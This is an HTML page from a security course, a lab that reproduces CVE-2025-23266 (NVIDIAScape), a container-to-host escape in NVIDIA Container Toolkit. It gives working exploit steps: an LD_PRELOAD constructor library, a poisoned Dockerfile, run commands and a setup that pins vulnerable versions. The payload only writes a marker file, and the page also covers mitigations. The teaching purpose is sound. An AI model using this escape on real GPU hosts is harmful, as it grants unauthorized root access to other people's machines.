@@ -1,0 +1,309 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>NVIDIA Container Toolkit Vulnerability</title>
+<link rel="stylesheet" href="assets/style.css">
+<script src="assets/render.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#content">Skip to content</a>
+<nav class="bar" aria-label="Section">
+  <a class="contents" href="index.html">Contents</a>
+  <a class="prev" href="7.1-threat-modeling.html" rel="prev"><span class="dir">Previous</span><span class="name">Threat Modeling with Adversary Matrices</span></a>
+  <a class="next" href="7.3-gpu-rowhammer.html" rel="next"><span class="dir">Next</span><span class="name">GPU RowHammer</span></a>
+</nav>
+<main class="sheet" id="content">
+<p class="kicker">Day 7 · 45 minutes</p><h1 id="day-7-—-section-2-nvidia-container-toolkit-vulnerability">Day 7 — Section 2: NVIDIA Container Toolkit Vulnerability</h1>
+<p>This controlled lab examines CVE-2025-23266 (NVIDIAScape) as a trust-boundary
+failure between an untrusted GPU container and a privileged host runtime hook.
+Use the provided disposable course environment or your own disposable lab host.</p>
+<h2 id="table-of-contents">Table of Contents</h2>
+<ul>
+<li><a href="#content--learning-objectives">Content &amp; Learning Objectives</a><ul>
+<li><a href="#nvidia-container-runtime-escape">NVIDIA container-runtime escape</a></li>
+</ul>
+</li>
+<li><a href="#nvidia-container-toolkit-escape">NVIDIA Container Toolkit Escape</a><ul>
+<li><a href="#what-you-are-exploiting">What you are exploiting</a></li>
+<li><a href="#prerequisites">Prerequisites</a></li>
+<li><a href="#setup">Setup</a></li>
+<li><a href="#step-1-write-pocc">Step 1: Write <code>poc.c</code></a></li>
+<li><a href="#step-2-write-dockerfile">Step 2: Write <code>Dockerfile</code></a></li>
+<li><a href="#step-3-build">Step 3: Build</a></li>
+<li><a href="#step-4-sanity-check-optional-no-docker">Step 4: Sanity check (optional, no Docker)</a></li>
+<li><a href="#step-5-run-the-exploit">Step 5: Run the exploit</a></li>
+<li><a href="#host-setup-for-self-testing">Host setup (for self-testing)</a></li>
+<li><a href="#troubleshooting">Troubleshooting</a></li>
+<li><a href="#security-takeaway">Security takeaway</a></li>
+</ul>
+</li>
+<li><a href="#summary">Summary</a><ul>
+<li><a href="#further-reading">Further Reading</a></li>
+</ul>
+</li>
+</ul>
+<h2 id="content--learning-objectives">Content &amp; Learning Objectives</h2>
+<h3 id="nvidia-container-runtime-escape">NVIDIA container-runtime escape</h3>
+<blockquote>
+<p><strong>Learning Objectives</strong>
+- Trace data and authority across the OCI hook boundary
+- Explain why inherited <code>LD_PRELOAD</code> reaches a privileged host process
+- Reproduce the issue in the controlled lab and verify the host-side effect
+- Identify the patch boundary and defense-in-depth controls</p>
+</blockquote>
+<h2 id="nvidia-container-toolkit-escape">NVIDIA Container Toolkit Escape</h2>
+<p>This is a hacking exercise. You will replicate <a href="https://www.wiz.io/blog/nvidia-ai-vulnerability-cve-2025-23266-nvidiascape">NVIDIAScape</a>, which is CVE-2025-23266 in NVIDIA Container Toolkit ≤ 1.17.7, and escape from a GPU container to execute arbitrary code on the host as root.</p>
+<h3 id="what-you-are-exploiting">What you are exploiting</h3>
+<p>When a container starts with <code>--runtime=nvidia --gpus=all</code>, the NVIDIA Container Toolkit registers an OCI <strong><code>createContainer</code> hook</strong> that runs <code>nvidia-ctk hook enable-cuda-compat</code> as a <strong>privileged host process</strong>.</p>
+<p>The bug: that hook <strong>inherits environment variables from the container image</strong>, including <code>LD_PRELOAD</code>. An attacker can preload a malicious <code>.so</code> into the hook process and run arbitrary code on the host.</p>
+<pre><code>docker run --runtime=nvidia --gpus=all &lt;malicious-image&gt;
+  → NVIDIA runtime registers createContainer hook
+  → hook inherits LD_PRELOAD from container ENV
+  → hook cwd is container root filesystem
+  → /proc/self/cwd/poc.so resolves to attacker's library in the image
+  → poc.so constructor runs on the HOST with hook privileges
+  → write /tmp/output-{yourname} (or any host path)
+</code></pre>
+<p><strong>Key resources:</strong>
+- <a href="https://www.wiz.io/blog/nvidia-ai-vulnerability-cve-2025-23266-nvidiascape">Wiz: NVIDIAScape / CVE-2025-23266</a>
+- <a href="https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2025-23266">CVE Details</a></p>
+<h3 id="prerequisites">Prerequisites</h3>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Requirement</th>
+<th>Notes</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Linux host with NVIDIA GPU + driver</td>
+<td><code>nvidia-smi</code> should work</td>
+</tr>
+<tr>
+<td>Docker with NVIDIA runtime</td>
+<td><code>docker run --runtime=nvidia --gpus=all ...</code></td>
+</tr>
+<tr>
+<td><strong>Vulnerable</strong> nvidia-container-toolkit</td>
+<td><strong>≤ 1.17.7</strong>, with <code>cuda-compat-mode=hook</code></td>
+</tr>
+<tr>
+<td><code>runc</code> version with hook env inheritance</td>
+<td>Tested with <code>runc 1.1.0-0ubuntu1</code>; newer <code>runc 1.3.4-0ubuntu1~22.04.1</code> does not reproduce this lab</td>
+</tr>
+<tr>
+<td>Regular user (non-root)</td>
+<td>Exploit must work without sudo</td>
+</tr>
+<tr>
+<td><code>gcc</code>, <code>make</code>, <code>docker</code></td>
+<td>For building <code>poc.so</code> and the image</td>
+</tr>
+</tbody>
+</table></div>
+<p>On the <strong>course lab machine</strong>, a vulnerable stack is pre-installed; do <strong>not</strong> install or upgrade NVIDIA packages.</p>
+<h3 id="setup">Setup</h3>
+<pre><code class="language-bash">cd 7.2-nvidia-container-toolkit/module1
+cp -r test day7-nvidia-{yourname}    # e.g. day7-nvidia-guava
+cd day7-nvidia-{yourname}
+</code></pre>
+<p>You should have:</p>
+<pre><code>day7-nvidia-{yourname}/
+├── poc.c        # your payload (edit this)
+├── Dockerfile   # malicious image (edit this)
+└── Makefile     # builds poc.so and Docker image
+</code></pre>
+<p>Ignore <code>module1/solution</code> unless you are stuck.</p>
+<h3 id="step-1-write-codetoken30end">Step 1: Write <code>poc.c</code></h3>
+<p>Use a <strong>constructor</strong> in a shared library: it runs automatically when the library is loaded via <code>LD_PRELOAD</code>.</p>
+<pre><code class="language-c">#include &lt;fcntl.h&gt;
+#include &lt;pwd.h&gt;
+#include &lt;string.h&gt;
+#include &lt;sys/types.h&gt;
+#include &lt;unistd.h&gt;
+
+void __attribute__((constructor)) init(void) {
+    struct passwd *pw = getpwuid(getuid());
+    const char *username = pw ? pw-&gt;pw_name : &quot;unknown&quot;;
+
+    char message[512] = &quot;look it's me, user &quot;;
+    strcat(message, username);
+    strcat(message, &quot;\n&quot;);
+
+    // Use a UNIQUE filename for your pair/team
+    int fd = open(&quot;/tmp/output-{yourname}&quot;, O_WRONLY | O_CREAT | O_APPEND, 0644);
+    if (fd != -1) {
+        write(fd, message, strlen(message));
+        close(fd);
+    }
+}
+</code></pre>
+<p>Replace <code>{yourname}</code> with something unique (e.g. <code>output-guava</code>, <code>output-pranav</code>).</p>
+<h3 id="step-2-write-codetoken35end">Step 2: Write <code>Dockerfile</code></h3>
+<pre><code class="language-dockerfile">FROM ubuntu:22.04
+
+ENV LD_PRELOAD=/proc/self/cwd/poc.so
+ADD poc.so /
+</code></pre>
+<ul>
+<li><code>ENV LD_PRELOAD=...</code>: poison the hook's environment</li>
+<li><code>/proc/self/cwd/poc.so</code>: resolves relative to the hook's working directory (container root)</li>
+<li><code>ADD poc.so /</code>: place the payload at <code>/poc.so</code> in the image</li>
+</ul>
+<h3 id="step-3-build">Step 3: Build</h3>
+<pre><code class="language-bash">make clean
+make
+</code></pre>
+<p>This runs:</p>
+<ol>
+<li><code>gcc -fPIC -shared -O2 -Wall poc.c -o poc.so</code></li>
+<li><code>docker build -t nvidia-ctk-image .</code></li>
+</ol>
+<p>Verify <code>poc.so</code> exists and the image built:</p>
+<pre><code class="language-bash">ls -l poc.so
+docker images nvidia-ctk-image
+</code></pre>
+<h3 id="step-4-sanity-check-optional-no-docker">Step 4: Sanity check (optional, no Docker)</h3>
+<p>Simulate loading your library into <code>nvidia-ctk</code> directly:</p>
+<pre><code class="language-bash">rm -f /tmp/output-{yourname}
+LD_PRELOAD=./poc.so nvidia-ctk --version
+cat /tmp/output-{yourname}
+</code></pre>
+<p>Expected:</p>
+<pre><code>look it's me, user &lt;your-username&gt;
+</code></pre>
+<p>This confirms the payload works. It does <strong>not</strong> prove the full container escape, only that <code>LD_PRELOAD</code> + your <code>.so</code> executes host-side code when <code>nvidia-ctk</code> starts.</p>
+<h3 id="step-5-run-the-exploit">Step 5: Run the exploit</h3>
+<pre><code class="language-bash">rm -f /tmp/output-{yourname}
+
+docker run --rm --runtime=nvidia --gpus=all nvidia-ctk-image echo hello
+
+ls -l /tmp/output-{yourname}
+cat /tmp/output-{yourname}
+</code></pre>
+<p><strong>Success:</strong> <code>/tmp/output-{yourname}</code> exists <strong>on the host</strong> after the container exits, even though you ran Docker as a regular user. The container only printed <code>hello</code>; the escape happened in the privileged hook before the container process started.</p>
+<p>Clean up:</p>
+<pre><code class="language-bash">sudo rm /tmp/output-{yourname}
+</code></pre>
+<h3 id="host-setup-for-self-testing">Host setup (for self-testing)</h3>
+<p>For self-study, use a disposable NVIDIA GPU host matching the tested stack below.
+The <a href="../7.2-nvidia-container-toolkit/module1/setup.txt">host setup commands</a> install the toolkit and configure hook
+mode. The lab needs control of the host runtime; an ordinary RunPod container is
+not sufficient.</p>
+<p>Known-good tested versions:</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Component</th>
+<th>Version</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>OS</td>
+<td>Ubuntu 22.04, Linux 5.15</td>
+</tr>
+<tr>
+<td>GPU / driver</td>
+<td>NVIDIA A10, driver 580.173.02</td>
+</tr>
+<tr>
+<td>Docker</td>
+<td>29.1.3-0ubuntu3~22.04.2</td>
+</tr>
+<tr>
+<td>containerd</td>
+<td>2.2.1-0ubuntu1~22.04.2</td>
+</tr>
+<tr>
+<td>runc</td>
+<td>1.1.0-0ubuntu1</td>
+</tr>
+<tr>
+<td>nvidia-container-toolkit</td>
+<td>1.17.7-1</td>
+</tr>
+<tr>
+<td>libnvidia-container</td>
+<td>1.17.7-1</td>
+</tr>
+<tr>
+<td>NVIDIA runtime mode</td>
+<td><code>legacy</code></td>
+</tr>
+<tr>
+<td>CUDA compat mode</td>
+<td><code>hook</code></td>
+</tr>
+</tbody>
+</table></div>
+<p>Summary:</p>
+<ol>
+<li>Install nvidia-container-toolkit <strong>1.17.7</strong> (do not use 1.17.8+ for the lab)</li>
+<li>Install and pin <code>runc 1.1.0-0ubuntu1</code></li>
+<li><code>sudo nvidia-ctk runtime configure --runtime=docker</code></li>
+<li><code>sudo nvidia-ctk config --in-place --set nvidia-container-runtime.mode=legacy --set nvidia-container-runtime.modes.legacy.cuda-compat-mode=hook</code></li>
+<li><code>sudo systemctl restart docker</code></li>
+</ol>
+<p>Default on patched installs is <code>cuda-compat-mode = "ldconfig"</code>, which does not use the vulnerable code path.</p>
+<h3 id="troubleshooting">Troubleshooting</h3>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Symptom</th>
+<th>Likely cause</th>
+<th>Fix</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Container runs but no <code>/tmp/output-*</code> on host</td>
+<td>Patched toolkit (≥ 1.17.8)</td>
+<td>Use lab VM or downgrade to 1.17.7</td>
+</tr>
+<tr>
+<td>Same as above</td>
+<td><code>cuda-compat-mode = "ldconfig"</code></td>
+<td>Set to <code>hook</code> and restart Docker</td>
+</tr>
+<tr>
+<td>Same as above</td>
+<td>Newer <code>runc</code> does not propagate the container env to the hook</td>
+<td>Use the lab VM or pin <code>runc 1.1.0-0ubuntu1</code></td>
+</tr>
+<tr>
+<td><code>docker: could not select device driver</code></td>
+<td>NVIDIA runtime not configured</td>
+<td><code>sudo nvidia-ctk runtime configure --runtime=docker</code></td>
+</tr>
+<tr>
+<td><code>LD_PRELOAD</code> test works, Docker does not</td>
+<td>Hook not inheriting env (patched)</td>
+<td>Vulnerable version + hook mode required</td>
+</tr>
+</tbody>
+</table></div>
+<h3 id="security-takeaway">Security takeaway</h3>
+<ul>
+<li>Containers are not a strong isolation boundary for GPU workloads.</li>
+<li>A misconfigured <strong>trusted host component</strong> (OCI hook) + classic <code>LD_PRELOAD</code> = full host compromise.</li>
+<li>Mitigation: upgrade to toolkit ≥ 1.17.8, or disable the cuda-compat hook via <code>disable-cuda-compat-lib-hook = true</code>.</li>
+</ul>
+<hr />
+<h2 id="summary">Summary</h2>
+<ul>
+<li>GPU-enablement hooks extend the container trust boundary into privileged host code.</li>
+<li>Host utilities must not inherit attacker-controlled container environment state.</li>
+<li>Patch the toolkit and constrain which workloads receive direct GPU-runtime access.</li>
+</ul>
+<h3 id="further-reading">Further Reading</h3>
+<ul>
+<li><a href="https://www.wiz.io/blog/nvidia-ai-vulnerability-cve-2025-23266-nvidiascape">Wiz analysis of NVIDIAScape</a></li>
+<li><a href="https://www.nvidia.com/en-us/security/">NVIDIA security advisories</a></li>
+</ul>
+</main>
+</body>
+</html>
